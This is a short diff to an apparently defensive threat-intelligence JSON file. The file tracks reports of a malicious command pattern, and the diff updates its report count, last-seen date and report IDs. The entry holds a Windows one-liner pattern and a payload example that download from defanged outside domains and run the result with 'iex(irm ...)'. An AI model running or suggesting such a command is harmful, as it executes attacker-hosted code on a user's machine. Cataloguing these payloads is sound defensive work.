@@ -669,9 +669,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 51,
+    "ReportCount": 52,
     "FirstSeen": "2026-12-07T15:37:43.650000+00:00",
-    "LastSeen": "2026-12-09T22:30:36.081000+00:00",
+    "LastSeen": "2026-12-10T12:22:59.206000+00:00",
     "ReportIds": [
       "cmxdfpc5500f00omlsbmkz1wt",
       "cmxdjb9xt01at0omler3ssuqe",
@@ -723,7 +723,8 @@
       "cmxgj1w3o071r0omlfclbphpf",
       "cmxglfumc001z0omlig6wxffn",
       "cmxgoqsbu08820omlgazg0473",
-      "cmxgpbzza09zt0omldyrxcj8g"
+      "cmxgpbzza09zt0omldyrxcj8g",
+      "cmxhj2gf801d20omlrnrnekb2"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
